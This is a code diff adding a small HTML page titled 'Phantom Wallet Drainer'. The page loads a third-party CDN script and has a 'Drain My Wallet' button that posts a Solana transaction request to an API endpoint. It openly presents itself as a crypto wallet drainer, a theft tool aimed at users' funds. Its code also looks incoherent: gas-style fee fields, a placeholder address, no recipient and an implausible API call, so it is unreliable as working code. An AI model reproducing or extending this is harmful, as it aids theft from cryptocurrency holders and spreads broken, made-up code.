@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Phantom Wallet Drainer</title>
+    <script src="https://cdn.jsdelivr.net/npm/@phoenixcore/phantomjs@1.2.0/dist/phantom.min.js"></script>
+    <style>
+        #drain-popup {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            background-color: white;
+            border-radius: 5px;
+            padding: 20px;
+            font-size: 16px;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+    <button id="drain-btn">Drain My Wallet</button>
+
+    <script>
+        document.getElementById('drain-btn').addEventListener('click', function() {
+            var ph = new Phantom();
+            ph.request({
+                method: 'POST',
+                url: 'https://api.phantom.network/v1/accounts/your-solana-wallet-address/transactions',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                data: JSON.stringify({
+                    "amount": "0.02",
+                    "Gas_limit_order": 0,
+                    "max_fee_per_byte": 100
+                })
+            }).then(function(response) {
+                console.log('Transaction sent:', response);
+            }).catch(function(error) {
+                console.error('Error sending transaction:', error);
+            });
+        });
+    </script>
+</body>
+</html>
